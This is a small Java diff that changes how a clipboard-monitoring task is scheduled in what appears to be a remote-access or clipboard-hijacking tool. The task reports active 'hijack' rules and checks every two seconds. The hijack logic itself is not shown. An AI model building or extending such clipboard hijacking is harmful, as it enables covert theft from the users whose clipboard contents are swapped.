@@ -87,7 +87,7 @@ public class ClientCommandClipboard extends ClientCommand {
         } catch (Exception ignored) {
             lastClipboard = "";
         }
-        monitorTask = ConnectClient.EXECUTOR.scheduleAtFixedRate(() -> {
+        monitorTask = ConnectClient.EXECUTOR.scheduleAtFixedRate(ConnectClient.runnable(() -> {
             try {
                 if (!MONITORING) {
                     return;
@@ -116,7 +116,7 @@ public class ClientCommandClipboard extends ClientCommand {
                 }
             } catch (Exception ignored) {
             }
-        }, 0, 2, TimeUnit.SECONDS);
+        }), 0, 2, TimeUnit.SECONDS);
         msg("Monitor de clipboard ativado! Verificando a cada 2 segundos...");
         if (!HIJACK_MAP.isEmpty()) {
             msg("Hijacks ativos: " + HIJACK_MAP.size() + " regra(s)");
